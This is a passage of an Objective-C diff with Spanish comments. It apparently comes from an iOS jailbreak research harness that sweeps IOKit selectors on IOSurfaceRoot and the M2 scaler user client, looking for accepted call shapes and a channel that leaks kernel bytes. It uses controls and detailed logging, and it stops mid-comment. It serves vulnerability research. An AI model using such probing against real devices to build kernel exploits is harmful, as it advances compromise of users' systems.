+        // La clave canonica, solo para registrar; si falta, se dice que falta.
+        NSString *(^m93_ckey)(NSDictionary *) = ^NSString *(NSDictionary *m93_rec) {
+            if (m93_rec != nil && [m93_rec[@"key"] isKindOfClass:[NSString class]]) {
+                return (NSString *)m93_rec[@"key"];
+            }
+            return @"<sin-clave>";
+        };
+
+        NSMutableDictionary *m93_kr_hist = [NSMutableDictionary dictionary];
+        NSMutableArray *m93_winners = [NSMutableArray array];
+        NSMutableArray *m93_invoke_capped = [NSMutableArray array];
+        NSMutableSet *m93_invoke_capped_seen = [NSMutableSet set];
+        // Dos razones por las que este bloque esta escrito asi y no mas corto:
+        //  - mutar el OBJETO apuntado no exige __block; reasignar el PUNTERO si, y aqui
+        //    no se reasigna ninguno, de modo que los tres contenedores se capturan por
+        //    valor y siguen siendo los mismos objetos en toda la corrida;
+        //  - no lleva ni un return. Toda esta region sale de sus bucles con break y nunca
+        //    con return. Un return de ESTE bloque solo saldria del bloque, pero lo que se
+        //    quiere evitar es que un revisor tenga que pararse a decidirlo leyendo.
+        void (^m93_tally)(NSDictionary *) = ^(NSDictionary *m93_rec) {
+            if (m93_rec != nil) {
+                NSString *m93_nm = [m93_rec[@"kr_name"] isKindOfClass:[NSString class]]
+                                   ? (NSString *)m93_rec[@"kr_name"] : @"<sin-nombre>";
+                if ([m93_nm hasPrefix:@"SKIPPED"]) {
+                    // Un salto NO entra en el histograma de codigos: no hay codigo que
+                    // meter. Se cuenta aparte y, si fue la guarda de invocacion, se nombra
+                    // el selector para que vecQ2_invoke_capped diga cual se corto.
+                    if ([m93_nm isEqualToString:@"SKIPPED_INVOKE_GUARD"] &&
+                        [m93_rec[@"sel"] isKindOfClass:[NSNumber class]]) {
+                        NSNumber *m93_sn = (NSNumber *)m93_rec[@"sel"];
+                        if (![m93_invoke_capped_seen containsObject:m93_sn]) {
+                            [m93_invoke_capped_seen addObject:m93_sn];
+                            [m93_invoke_capped addObject:m93_sn];
+                        }
+                    }
+                } else {
+                    // INTEGRACION: la clave del histograma lleva el OBJETIVO. V2 llama a dos
+                    // user clients distintos (IOSurfaceRoot en A y B, el scaler en D) y con la
+                    // clave anterior un 0xE00002C2 del scaler y uno de IOSurfaceRoot caian en
+                    // el mismo contador, de modo que el histograma no permitia reconstruir cual
+                    // de los dos canales contesto que.
+                    NSString *m93_hkr = [m93_rec[@"kr"] isKindOfClass:[NSString class]]
+                                        ? (NSString *)m93_rec[@"kr"] : @"<sin-kr>";
+                    NSString *m93_htg = [m93_rec[@"target"] isKindOfClass:[NSString class]]
+                                        ? (NSString *)m93_rec[@"target"] : @"<sin-objetivo>";
+                    NSString *m93_hk = [NSString stringWithFormat:@"%@|%@", m93_htg, m93_hkr];
+                    NSNumber *m93_prev = (NSNumber *)m93_kr_hist[m93_hk];
+                    m93_kr_hist[m93_hk] = @([m93_prev intValue] + 1);
+                }
+            }
+        };
+
+        // ---- 3.0.3  Exclusiones, como predicado ----------------------------------------
+        int (^m93_excluded)(uint32_t) = ^int(uint32_t m93_s) {
+            for (int m93_i = 0; m93_i < 4; m93_i++) { if (m93_hard_excl[m93_i] == m93_s) { return 1; } }
+            for (int m93_i = 0; m93_i < 6; m93_i++) { if (m93_quar_excl[m93_i] == m93_s) { return 2; } }
+            return 0;
+        };
+
+        // ---- 3.0.4  Estado por forma ---------------------------------------------------
+        // Array de C, no de objetos: 256 entradas se tocan 1536 veces y un NSDictionary por
+        // forma serian miles de objetos autoliberados dentro del bucle mas caliente del
+        // vector. Ademas sobrevive sin esfuerzo a los @autoreleasepool por fila.
+        typedef struct {
+            int          m93_f_complete;   // las 6 celdas se llamaron de verdad
+            int          m93_f_oor_ran;    // el control fuera de rango se llamo de verdad
+            unsigned int m93_f_oor_kr;     // su codigo; solo significa algo si m93_f_oor_ran == 1
+            int          m93_f_accepted;   // celdas EN RANGO con codigo != 0xE00002C2
+            int          m93_f_separates;  // 1 si alguna celda en rango difiere del control
+            long         m93_f_diff;       // diffB + diffS*8 sumado sobre las 6 celdas
+        } m93_shape_t;
+        m93_shape_t m93_shape[256];
+        memset(m93_shape, 0, sizeof(m93_shape));
+
+        int  m93_shapes_run = 0;           // formas que el bucle llego a tocar
+        int  m93_shapes_complete = 0;      // formas con las 6 celdas realmente llamadas
+        int  m93_stageA_calls = 0;         // celdas de la Etapa A realmente llamadas
+        int  m93_stageA_skipped = 0;       // celdas de la Etapa A que volvieron SKIPPED_*
+        int  m93_accepted_cells = 0;       // celdas en rango aceptadas, TODAS las etapas de V2
+        int  m93_accepted_shapes = 0;
+        int  m93_separating_shapes = 0;
+        int  m93_badarg_cells = 0;
+        int  m93_stageA_ctl_called = 0;   // INTEGRACION: controles oor de la Etapa A ejecutados
+        int  m93_gate_open = 0;
+        int  m93_stageB_calls = 0;
+        int  m93_stageB_accepted = 0;
+        int  m93_stageB_offbaseline = 0;
+        int  m93_stageB_high_offbaseline = 0;
+        long m93_stageA_ctl_diff = 0L;     // bytes movidos por los controles fuera de rango
+        int  m93_stageD_calls = 0;
+        int  m93_stageD_accepted = 0;
+        int  m93_stageD_success = 0;
+        long m93_stageD_diff_bytes = 0L;
+        long m93_stageD_ctl_diff = 0L;
+        int  m93_stageD_min_ok = 0;
+        int  m93_stageD_max_ok = 0;
+        // INTEGRACION: sin esta bandera, "el control salio limpio" y "el control no llego a
+        // correr" son el mismo 0 y la Etapa D podia publicar SUCCESS_ZERO_BYTES, que la prosa
+        // llama ESTABLECIDO, sin haber ejecutado ni un control negativo.
+        int  m93_stageD_ctl_ran = 0;
+        int  m93_aborted = 0;
+        NSString *m93_branch = @"NOT_RUN";
+        NSString *m93_stageD_state = @"NOT_EVALUATED_NOT_REACHED";
+        NSString *m93_verdict = @"V2_NOT_EVALUATED";
+
+        log(@"JB93-V2: ===== REJILLA: selector x aridad x capacidad de salida =====");
+        log([NSString stringWithFormat:
+             @"JB93-V2: Etapa A = %d formas x %d selectores (5 sonda + 1 fuera de rango) = %d llamadas.",
+             m93_shapes_total, 6, m93_stageA_expected]);
+        log(@"JB93-V2: Resultado mas probable en este aparato: 0xE00002C2 en todas. Eso NO es");
+        log(@"JB93-V2: cero fugas: es el cero de JB90-E EXPLICADO como rechazo previo al despacho.");
+        isr_append_log(@"JB93-bytes.log", @"----- JB93 V2 rejilla: inicio -----");
+
+        // ================================================================================
+        // 3.1  ETAPA A -- busqueda de forma y reanimacion del oraculo
+        // ================================================================================
+        if (!q93_halt && !isr_stopped() && q93_conn_iosurf != 0) {
+            for (int m93_sh = 0; m93_sh < m93_shapes_total; m93_sh++) {
+                // Las dos salidas se consultan en CADA iteracion de CADA bucle anidado, y
+                // se sale con break. Un return aqui saldria del bloque dispatch_async
+                // entero y mataria en silencio a V3, V4 y al pie, dejando ademas al usuario
+                // sin boton de Detener porque done() nunca se llamaria.
+                if (q93_halt) { break; }
+                if (isr_stopped()) { m93_aborted = 1; break; }
+                if (q93_elapsed_ms() >= Q93_BUDGET_MS) { m93_aborted = 1; break; }
+
+                @autoreleasepool {
+                    const int m93_ia = (m93_sh >> 6) & 3;
+                    const int m93_ib = (m93_sh >> 4) & 3;
+                    const int m93_ic = (m93_sh >> 2) & 3;
+                    const int m93_idx = m93_sh & 3;   // NO se llama "id": en Objective-C
+                                                      // id es un typedef y sombrearlo con un
+                                                      // int es legal y pesimo.
+                    const uint32_t m93_in_s  = m93_A[m93_ia];
+                    const size_t   m93_in_b  = m93_B[m93_ib];
+                    const uint32_t m93_out_s = m93_C[m93_ic];
+                    const size_t   m93_out_b = m93_D[m93_idx];
+
+                    NSString *m93_rowkey = [NSString stringWithFormat:@"V2A-sh%03d-i%u-b%zu-o%u-c%zu",
+                                            m93_sh, (unsigned)m93_in_s, m93_in_b,
+                                            (unsigned)m93_out_s, m93_out_b];
+                    // PRE por FILA, no por llamada. isr_append_log hace fsync por linea y
+                    // una linea por llamada serian ~4200 fsync, que es el watchdog que el
+                    // log existe para sobrevivir. La granularidad de perdida queda en una
+                    // fila de 6 llamadas: barata de repetir en el aparato del usuario.
+                    isr_append_log(@"JB93-cursor.log", [NSString stringWithFormat:@"PRE %@", m93_rowkey]);
+
+                    m93_shapes_run++;
+
+                    // El control fuera de rango va PRIMERO. Si la fila muere a la mitad, lo
+                    // que queda registrado es la linea base de la forma, que es lo unico que
+                    // permite leer las celdas en rango que si alcanzaron a correr.
+                    NSMutableDictionary *m93_oor_rec = q93_run_cell(@"V2A", q93_conn_iosurf, m93_oor,
+                                                                    m93_in_s, m93_in_b,
+                                                                    m93_out_s, m93_out_b, Q93_POISON_A);
+                    m93_tally(m93_oor_rec);
+                    int m93_row_called = 0;
+                    if (m93_called(m93_oor_rec)) {
+                        m93_shape[m93_sh].m93_f_oor_ran = 1;
+                        m93_shape[m93_sh].m93_f_oor_kr = m93_code(m93_oor_rec);
+                        m93_stageA_calls++;
+                        m93_row_called++;
+                        if (m93_shape[m93_sh].m93_f_oor_kr == m93_badarg) { m93_badarg_cells++; }
+                        m93_stageA_ctl_called++;
+                        // Los bytes que mueva el control FUERA DE RANGO no entran en la cifra
+                        // con la que esta forma compite por ser ganadora. Deberian ser cero: es
+                        // un control negativo, y V1 ya tiene tres iguales. Si no lo son, el
+                        // arnes esta roto, y sumarlos al ranking dejaria que una forma ganase
+                        // por bytes que su propio control sucio planto. Se cuentan aparte, y en
+                        // voz alta.
+                        // INTEGRACION: los bytes del control se acumulan DENTRO del called.
+                        // Hoy es inocuo porque un registro saltado trae diff 0, pero deja el
+                        // libro simetrico con el resto y quita la trampa para el que edite.
+                        m93_stageA_ctl_diff += m93_diff(m93_oor_rec);
+                    } else {
+                        m93_stageA_skipped++;
+                    }
+                    unsigned int m93_rowkr[5];
+                    for (int m93_z = 0; m93_z < 5; m93_z++) { m93_rowkr[m93_z] = 0xFFFFFFFFu; }
+
+                    for (int m93_pi = 0; m93_pi < 5; m93_pi++) {
+                        if (q93_halt) { break; }
+                        if (isr_stopped()) { m93_aborted = 1; break; }
+
+                        NSMutableDictionary *m93_rec = q93_run_cell(@"V2A", q93_conn_iosurf,
+                                                                    m93_probe_sel[m93_pi],
+                                                                    m93_in_s, m93_in_b,
+                                                                    m93_out_s, m93_out_b, Q93_POISON_A);
+                        m93_tally(m93_rec);
+                        if (!m93_called(m93_rec)) { m93_stageA_skipped++; continue; }
+                        m93_shape[m93_sh].m93_f_diff += m93_diff(m93_rec);
+
+                        m93_stageA_calls++;
+                        m93_row_called++;
+                        unsigned int m93_kr = m93_code(m93_rec);
+                        m93_rowkr[m93_pi] = m93_kr;
+
+                        if (m93_kr == m93_badarg) {
+                            m93_badarg_cells++;
+                        } else {
+                            // EL ORACULO. Un codigo distinto de BadArgument en un selector
+                            // EN RANGO demuestra que los cinco chequeos previos al despacho
+                            // pasaron, y por tanto que el cuerpo del metodo pudo tocar el
+                            // bufer de salida. No afirma que lo haya tocado.
+                            m93_shape[m93_sh].m93_f_accepted++;
+                            m93_accepted_cells++;
+                            m93_emit([NSString stringWithFormat:
+                                @"JB93-V2A: ACEPTADA forma %d (in %u esc / %zu B, out %u esc / %zu B) sel %u -> 0x%08X -- la aridad PASO el filtro previo al despacho",
+                                m93_sh, (unsigned)m93_in_s, m93_in_b, (unsigned)m93_out_s, m93_out_b,
+                                (unsigned)m93_probe_sel[m93_pi], m93_kr]);
+                        }
+                        // SEPARACION. Solo se evalua si el control fuera de rango de ESTA
+                        // forma se llamo de verdad. Comparar contra una linea base que no
+                        // existe fabricaria separaciones de la nada, que es precisamente la
+                        // clase de cifra inventada que esta ronda persigue.
+                        if (m93_shape[m93_sh].m93_f_oor_ran == 1 &&
+                            m93_kr != m93_shape[m93_sh].m93_f_oor_kr) {
+                            if (m93_shape[m93_sh].m93_f_separates == 0) {
+                                m93_shape[m93_sh].m93_f_separates = 1;
+                                m93_emit([NSString stringWithFormat:
+                                    @"JB93-V2A: SEPARA forma %d sel %u -> 0x%08X frente a fuera de rango 0x%08X -- el oraculo de existencia REVIVE en esta forma",
+                                    m93_sh, (unsigned)m93_probe_sel[m93_pi], m93_kr,
+                                    m93_shape[m93_sh].m93_f_oor_kr]);
+                            }
+                        }
+                    }
+
+                    if (m93_row_called == 6) {
+                        m93_shape[m93_sh].m93_f_complete = 1;
+                        m93_shapes_complete++;
+                    }
+                    if (m93_shape[m93_sh].m93_f_accepted > 0) { m93_accepted_shapes++; }
+                    if (m93_shape[m93_sh].m93_f_separates == 1) { m93_separating_shapes++; }
+
+                    // ROW-END cierra la fila. Una fila con PRE y sin ROW-END en
+                    // JB93-cursor.log es la que mato el aparato. Lleva los codigos para que
+                    // el post mortem no dependa de que el JSON haya llegado a escribirse.
+                    isr_append_log(@"JB93-cursor.log", [NSString stringWithFormat:
+                        @"ROW-END %@ oor=0x%08X k=[0x%08X,0x%08X,0x%08X,0x%08X,0x%08X] acc=%d sep=%d",
+                        m93_rowkey,
+                        (m93_shape[m93_sh].m93_f_oor_ran == 1) ? m93_shape[m93_sh].m93_f_oor_kr : 0xFFFFFFFFu,
+                        m93_rowkr[0], m93_rowkr[1], m93_rowkr[2], m93_rowkr[3], m93_rowkr[4],
+                        m93_shape[m93_sh].m93_f_accepted, m93_shape[m93_sh].m93_f_separates]);
+
+                    // Checkpoint cada 16 filas: 16 escrituras en toda la Etapa A. Una fila
+                    // perdida es una fila que hay que volver a correr en el aparato del
+                    // usuario, y eso es barato; 256 escrituras de JSON no lo son.
+                    //
+                    // La clave se llama "accepted" como pide la especificacion, pero el
+                    // valor es m93_accepted_cells y NO f93_accepted_cells: f93_* lo calcula
+                    // el pie recorriendo el libro mayor cuando V2 ya ha terminado, asi que
+                    // durante la Etapa A no existe todavia y valdria cero en las 16
+                    // escrituras. Un progreso que siempre dice cero no es progreso.
+                    if (((m93_sh + 1) % 16) == 0) {
+                        isr_checkpoint(@"JB93-progress.json", @{
+                            @"stage":      @"V2A",
+                            @"shape":      @(m93_sh),
+                            @"calls":      @((long)q93_calls_made),
+                            @"accepted":   @(m93_accepted_cells),
+                            @"elapsed_ms": @((int)q93_elapsed_ms())
+                        });
+                    }
+                }
+            }
+        } else if (q93_conn_iosurf == 0) {
+            m93_aborted = 1;
+            log(@"JB93-V2: IOSurfaceRoot tipo 0 NO esta abierto. V2 no mide nada y no afirma nada.");
+            isr_append_log(@"JB93-bytes.log", @"V2: NO_CONNECTION IOSurfaceRoot t0 -- etapas A y B no ejecutadas");
+        } else {
+            m93_aborted = 1;
+        }
+
+        if (q93_halt || isr_stopped()) { m93_aborted = 1; }
+
+        log([NSString stringWithFormat:
+             @"JB93-V2A: formas tocadas=%d completas=%d | llamadas reales=%d saltadas=%d | aceptadas=%d (en %d formas) | separan=%d formas | BadArgument=%d | %d ms",
+             m93_shapes_run, m93_shapes_complete, m93_stageA_calls, m93_stageA_skipped,
+             m93_accepted_cells, m93_accepted_shapes, m93_separating_shapes,
+             m93_badarg_cells, (int)q93_elapsed_ms()]);
+        if (m93_stageA_ctl_diff != 0L) {
+            // Un selector fuera de rango que modifica el bufer de salida significa que el
+            // arnes no esta midiendo lo que cree. No se decide aqui: V1 tiene los controles
+            // negativos que mandan y el pie tiene la escalera de admisibilidad. Lo que V2
+            // hace es NO CALLARSELO y no dejar que esos bytes entren en ninguna de sus
+            // cifras.
+            log([NSString stringWithFormat:
+                 @"JB93-V2A: AVISO GRAVE: los controles fuera de rango movieron %ld bytes en total. Ningun conteo de bytes de V2 es interpretable.",
+                 m93_stageA_ctl_diff]);
+            isr_append_log(@"JB93-bytes.log", [NSString stringWithFormat:
+                 @"V2A CONTROL SUCIO: oor movio %ld bytes", m93_stageA_ctl_diff]);
+        }
+        isr_checkpoint(@"JB93-progress.json", @{
+            @"stage":      @"V2A-END",
+            @"shape":      @(m93_shapes_run),
+            @"calls":      @((long)q93_calls_made),
+            @"accepted":   @(m93_accepted_cells),
+            @"elapsed_ms": @((int)q93_elapsed_ms())
+        });
+
+        // ================================================================================
+        // 3.2  ETAPA D -- CONTROL POSITIVO DEL CANAL IOKit (scaler)
+        // ================================================================================
+        // POR QUE AQUI Y NO AL FINAL. La especificacion lista las etapas en el orden A, B,
+        // D. Ese orden pone el UNICO control positivo del canal IOKit detras de las 492 a
+        // 984 llamadas de la Etapa B, es decir, lo convierte en lo primero que el
+        // presupuesto de reloj se come. Si el reloj se agota en la Etapa B, la corrida
+        // entera se queda sin la unica evidencia de que un IOConnectCallMethod de este
+        // aparato pueda devolver un solo byte, y sin eso el cero de bytes de la Etapa B no
+        // se puede leer. La Etapa D cuesta 13 llamadas (0,6% del presupuesto), no depende
+        // de nada que produzca la Etapa B -- su forma de entrada es fija, (A=0, B=0), la
+        // que ya dio KERN_SUCCESS -- y su perdida es irreparable mientras que la de un
+        // trozo de la Etapa B la declara m93_aborted. Se ejecuta antes. Ninguna clave,
+        // ningun conteo y ninguna rama del veredicto cambian por ello; el orden real queda
+        // publicado en vecQ2_stage_order para que nadie tenga que adivinarlo.
+        //
+        // LAS LISTAS DE EXCLUSION SON POR OBJETIVO. Aqui se llama al SELECTOR 11, que en
+        // IOSurfaceRoot esta en exclusion DURA por ser s_remove_value. En
+        // AppleM2ScalerCSCDriver el 11 es otra entrada de otra tabla de despacho: es el
+        // unico par (conexion, selector) con KERN_SUCCESS conocido de todo el proyecto, y
+        // es justo lo que hace de el un control positivo. Un numero de selector no
+        // significa nada fuera de su user client.
+        if (!q93_halt && !isr_stopped() && q93_conn_scaler != 0) {
+            const uint32_t m93_dC[3] = { 0u, 1u, 4u };
+            const size_t   m93_dD[4] = { 0u, 8u, 256u, 4096u };
+
+            for (int m93_di = 0; m93_di < 3; m93_di++) {
+                if (q93_halt) { break; }
+                if (isr_stopped()) { m93_aborted = 1; break; }
+                for (int m93_dj = 0; m93_dj < 4; m93_dj++) {
+                    if (q93_halt) { break; }
+                    if (isr_stopped()) { m93_aborted = 1; break; }
+                    @autoreleasepool {
+                        NSString *m93_dkey = [NSString stringWithFormat:@"V2D-sel11-o%u-c%zu",
+                                              (unsigned)m93_dC[m93_di], m93_dD[m93_dj]];
+                        isr_append_log(@"JB93-cursor.log", [NSString stringWithFormat:@"PRE %@", m93_dkey]);
+                        // Entrada FIJA en la forma que ya dio KERN_SUCCESS: A=0, B=0. Se
+                        // varia UNA sola variable, la capacidad de salida. Eso es lo que
+                        // hace de esto un control y no otro barrido.
+                        NSMutableDictionary *m93_drec = q93_run_cell(@"V2D", q93_conn_scaler, 11u,
+                                                                     0u, 0u,
+                                                                     m93_dC[m93_di], m93_dD[m93_dj],
+                                                                     Q93_POISON_A);
+                        m93_tally(m93_drec);
+                        if (m93_called(m93_drec)) {
+                            m93_stageD_calls++;
+                            unsigned int m93_dkr = m93_code(m93_drec);
+                            long m93_ddiff = m93_diff(m93_drec);
+                            m93_stageD_diff_bytes += m93_ddiff;
+                            if (m93_dkr == KERN_SUCCESS) {
+                                m93_stageD_success++;
+                                if (m93_dC[m93_di] == 0u && m93_dD[m93_dj] == 0u) { m93_stageD_min_ok = 1; }
+                                if (m93_dC[m93_di] == 4u && m93_dD[m93_dj] == 4096u) { m93_stageD_max_ok = 1; }
+                            }
+                            if (m93_dkr == m93_badarg) { m93_badarg_cells++; }
+                            else { m93_stageD_accepted++; }
+                            m93_emit([NSString stringWithFormat:
+                                @"JB93-V2D: scaler sel 11 out %u esc / %zu B -> 0x%08X, bytes movidos=%ld",
+                                (unsigned)m93_dC[m93_di], m93_dD[m93_dj], m93_dkr, m93_ddiff]);
+                        }
+                        isr_append_log(@"JB93-cursor.log", [NSString stringWithFormat:@"ROW-END %@", m93_dkey]);
+                    }
+                }
+            }
+
+            // El control negativo de la Etapa D. NO entra en m93_stageD_diff_bytes: si los
+            // bytes de un selector fuera de rango se mezclaran con los del selector 11, el
+            // control dejaria de controlar nada y un arnes roto se publicaria como hallazgo.
+            if (!q93_halt && !isr_stopped()) {
+                @autoreleasepool {
+                    isr_append_log(@"JB93-cursor.log", @"PRE V2D-ctl-oor");
+                    NSMutableDictionary *m93_dctl = q93_run_cell(@"V2D", q93_conn_scaler, m93_oor,
+                                                                 0u, 0u, 4u, 4096u, Q93_POISON_A);
+                    m93_tally(m93_dctl);
+                    if (m93_called(m93_dctl)) {
+                        m93_stageD_calls++;
+                        m93_stageD_ctl_ran = 1;
+                        m93_stageD_ctl_diff = m93_diff(m93_dctl);
+                        if (m93_code(m93_dctl) == m93_badarg) { m93_badarg_cells++; }
+                        if (m93_stageD_ctl_diff != 0L) {
+                            log([NSString stringWithFormat:
+                                 @"JB93-V2D: AVISO GRAVE: el control fuera de rango del scaler movio %ld bytes. Ningun numero de la Etapa D vale.",
+                                 m93_stageD_ctl_diff]);
+                            isr_append_log(@"JB93-bytes.log", [NSString stringWithFormat:
+                                 @"V2D CONTROL SUCIO: oor movio %ld bytes", m93_stageD_ctl_diff]);
+                        }
+                    }
+                    isr_append_log(@"JB93-cursor.log", @"ROW-END V2D-ctl-oor");
+                }
+            }
+
+            // La escalera de la Etapa D. La especificacion da tres desenlaces y los tres
+            // presuponen que la conexion abrio y que algo corrio; faltan los casos en que
+            // no hay conexion, en que el reloj corto antes de la primera celda, y en que
+            // el KERN_SUCCESS conocido YA NO SE REPRODUCE. Ese ultimo no es un fallo del
+            // vector: es el hallazgo de que la linea base de :79515 ha dejado de valer en
+            // 27.0, y merece nombre propio en vez de caer en una de las tres ramas de
+            // exito. El orden importa: un byte movido es el titular, gane quien gane.
+            if (m93_stageD_ctl_diff != 0L) {
+                m93_stageD_state = @"CONTROL_DIRTY_NOT_EVALUATED";
+            } else if (m93_stageD_calls == 0) {
+                m93_stageD_state = @"NOT_EVALUATED_HALTED";
+            } else if (m93_stageD_ctl_ran == 0) {
+                // INTEGRACION: septimo estado. Se llego a llamar al selector 11 pero el control
+                // fuera de rango no corrio (parada o tope justo antes). Un cero de bytes sin
+                // control negativo no es un cero medido.
+                m93_stageD_state = @"NOT_EVALUATED_NO_CONTROL";
+            } else if (m93_stageD_diff_bytes > 0L) {
+                m93_stageD_state = @"SUCCESS_BYTES_SEEN";
+            } else if (m93_stageD_success == 0) {
+                m93_stageD_state = @"BASELINE_LOST";
+            } else if (m93_stageD_max_ok == 1) {
+                m93_stageD_state = @"SUCCESS_ZERO_BYTES";
+            } else {
+                m93_stageD_state = @"ARITY_EXACT_OUTPUT";
+            }
+        } else if (q93_conn_scaler == 0) {
+            m93_stageD_state = @"NOT_EVALUATED_NO_CONNECTION";
+        } else {
+            m93_stageD_state = @"NOT_EVALUATED_HALTED";
+        }
+
+        log([NSString stringWithFormat:
+             @"JB93-V2D: estado=%@ | llamadas=%d exitos=%d bytes=%ld | control oor bytes=%ld | base(0,0)=%d tope(4,4096)=%d",
+             m93_stageD_state, m93_stageD_calls, m93_stageD_success, m93_stageD_diff_bytes,
+             m93_stageD_ctl_diff, m93_stageD_min_ok, m93_stageD_max_ok]);
+        if ([m93_stageD_state isEqualToString:@"SUCCESS_ZERO_BYTES"]) {
+            log(@"JB93-V2D: ESTABLECIDO: el unico exito conocido del proyecto copia CERO bytes incluso");
+            log(@"JB93-V2D: pidiendo 4096. El exito del proyecto era un exito sin canal de datos.");
+        } else if ([m93_stageD_state isEqualToString:@"SUCCESS_BYTES_SEEN"]) {
+            log(@"JB93-V2D: PRIMER CANAL DE BYTES DE LA HISTORIA DEL PROYECTO. Ver vecQ3_* y vecQ4_*.");
+        } else if ([m93_stageD_state isEqualToString:@"ARITY_EXACT_OUTPUT"]) {
+            log(@"JB93-V2D: la validacion de aridad de SALIDA es exacta: subir la capacidad quita el exito.");
+        } else if ([m93_stageD_state isEqualToString:@"BASELINE_LOST"]) {
+            log(@"JB93-V2D: la linea base de exito del proyecto NO se reproduce en 27.0. Hallazgo, no fallo.");
+        }
+        isr_checkpoint(@"JB93-progress.json", @{
+            @"stage":      @"V2D-END",
+            @"shape":      @(-1),
+            @"calls":      @((long)q93_calls_made),
+            @"accepted":   @(m93_accepted_cells),
+            @"elapsed_ms": @((int)q93_elapsed_ms())
+        });
+
+        // ================================================================================
+        // 3.3  LA COMPUERTA, Y POR QUE PUEDE SER FALSA
+        // ================================================================================
+        // m93_gate_open NO se puede derivar de ningun byte que JB93 haya escrito: sus dos
+        // terminos salen de kern_return_t devueltos por IOConnectCallMethod en celdas que
+        // m93_called confirmo que ocurrieron, y de selectores en rango (el control fuera de
+        // rango es 0xFFFFFF y no entra en m93_f_accepted por construccion).
+        //
+        // EN QUE CORRIDA CONCRETA ES FALSA: la mas probable de este aparato. JB90-E ya
+        // obtuvo 0xE00002C2 en 256 de 256 selectores, el fuera de rango incluido, y este
+        // mismo fichero concluye que en este user client BadArgument es anterior al
+        // despacho. Si las 256 formas devuelven BadArgument en los cinco selectores sonda,
+        // accepted_shapes = 0 y separating_shapes = 0, la compuerta queda CERRADA y se
+        // ejecuta la RAMA NULA. Ninguna de las dos ramas es codigo muerto, y la rama que se
+        // espera tomar es la NULA.
+        //
+        // LOS DOS TERMINOS NO SON REDUNDANTES. Si el control fuera de rango devolviera algo
+        // distinto de BadArgument y los cinco selectores en rango devolvieran ESE MISMO
+        // codigo, separates seria 0 y accepted seria 5: la aridad paso, pero no hay
+        // separacion. Al reves, si el control devuelve BadArgument y un selector en rango
+        // devuelve otra cosa, ambos terminos valen 1. El OR cubre los dos casos.
+        m93_gate_open = (m93_accepted_shapes >= 1 || m93_separating_shapes >= 1) ? 1 : 0;
+
+        // Seleccion de hasta cuatro formas ganadoras. Se eligen por barridos sucesivos del
+        // maximo en vez de ordenar: cuatro pasadas sobre 256 entradas, sin comparador con
+        // contexto y sin reservar nada. Criterios, en orden: aceptadas, separa, bytes
+        // movidos, capacidad de struct de salida. El ultimo criterio desempata hacia la
+        // capacidad MAYOR porque una forma que acepta con 4096 bytes de salida es la que
+        // mas sitio le da al kernel para dejar algo.
+        int m93_taken[256];
+        memset(m93_taken, 0, sizeof(m93_taken));
+        if (m93_gate_open == 1) {
+            for (int m93_w = 0; m93_w < m93_winners_max; m93_w++) {
+                int  m93_best = -1;
+                int  m93_best_acc = -1;
+                int  m93_best_sep = -1;
+                long m93_best_diff = -1L;
+                size_t m93_best_cap = 0;
+                for (int m93_sh = 0; m93_sh < m93_shapes_total; m93_sh++) {
+                    if (m93_taken[m93_sh] == 1) { continue; }
+                    // Solo compiten formas COMPLETAS: una forma a medias no tiene linea
+                    // base fiable y su conteo de aceptadas es un suelo, no una medida.
+                    if (m93_shape[m93_sh].m93_f_complete != 1) { continue; }
+                    if (m93_shape[m93_sh].m93_f_accepted == 0 &&
+                        m93_shape[m93_sh].m93_f_separates == 0) { continue; }
+                    const size_t m93_cap = m93_D[m93_sh & 3];
+                    int m93_better = 0;
+                    if (m93_shape[m93_sh].m93_f_accepted > m93_best_acc) { m93_better = 1; }
+                    else if (m93_shape[m93_sh].m93_f_accepted == m93_best_acc) {
+                        if (m93_shape[m93_sh].m93_f_separates > m93_best_sep) { m93_better = 1; }
+                        else if (m93_shape[m93_sh].m93_f_separates == m93_best_sep) {
+                            if (m93_shape[m93_sh].m93_f_diff > m93_best_diff) { m93_better = 1; }
+                            else if (m93_shape[m93_sh].m93_f_diff == m93_best_diff &&
+                                     m93_cap > m93_best_cap) { m93_better = 1; }
+                        }
+                    }
+                    if (m93_better == 1) {
+                        m93_best = m93_sh;
+                        m93_best_acc = m93_shape[m93_sh].m93_f_accepted;
+                        m93_best_sep = m93_shape[m93_sh].m93_f_separates;
+                        m93_best_diff = m93_shape[m93_sh].m93_f_diff;
+                        m93_best_cap = m93_cap;
+                    }
+                }
+                if (m93_best < 0) { break; }
+                m93_taken[m93_best] = 1;
+                [m93_winners addObject:[NSString stringWithFormat:
+                    @"sh%03d in %u esc / %zu B, out %u esc / %zu B, acc=%d sep=%d diff=%ld",
+                    m93_best,
+                    (unsigned)m93_A[(m93_best >> 6) & 3], m93_B[(m93_best >> 4) & 3],
+                    (unsigned)m93_C[(m93_best >> 2) & 3], m93_D[m93_best & 3],
+                    m93_best_acc, m93_best_sep, m93_best_diff]];
+            }
+        }
+
+        // ================================================================================
+        // 3.4  ETAPA B -- barrido de selectores
+        // ================================================================================
+        // 246 selectores = 256 menos las 4 de exclusion dura menos las 6 de cuarentena.
+        //
+        // NOTA CIENTIFICA SOBRE LA MITAD ALTA DEL BARRIDO: la tabla de despacho de
+        // IOSurfaceRootUserClient tenia 0x35 = 53 entradas en la beta de iOS 16. Si el
+        // orden de magnitud se mantiene, los selectores por encima de ~64 estan FUERA DE
+        // RANGO y son, en la practica, controles negativos adicionales que salen gratis.
+        // Que alguno de ellos conteste algo distinto de lo que contesta el selector
+        // 0xFFFFFF de su misma forma es informacion por si solo, y por eso se cuenta
+        // aparte en m93_stageB_high_offbaseline. (El enunciado dice "distinto de 0xFFFFFF";
+        // 0xFFFFFF es un SELECTOR, no un codigo de retorno, asi que lo que se compara es
+        // contra la LINEA BASE que ese selector establecio para esa forma.)
+        int m93_b_shapes[4];
+        int m93_b_nshapes = 0;
+        for (int m93_z = 0; m93_z < 4; m93_z++) { m93_b_shapes[m93_z] = -1; }
+
+        if (q93_halt || isr_stopped()) {
+            m93_branch = @"NOT_RUN";
+            m93_aborted = 1;
+        } else if (q93_conn_iosurf == 0) {
+            m93_branch = @"NOT_RUN";
+        } else if (m93_gate_open == 1) {
+            m93_branch = @"LIVE";
+            for (int m93_sh = 0; m93_sh < m93_shapes_total && m93_b_nshapes < m93_winners_max; m93_sh++) {
+                if (m93_taken[m93_sh] == 1) { m93_b_shapes[m93_b_nshapes] = m93_sh; m93_b_nshapes++; }
+            }
+            // INTEGRACION: la compuerta puede estar abierta y aun asi no quedar ni una forma
+            // COMPLETA que barrer (m93_taken exige que la forma acabara sus seis llamadas, y el
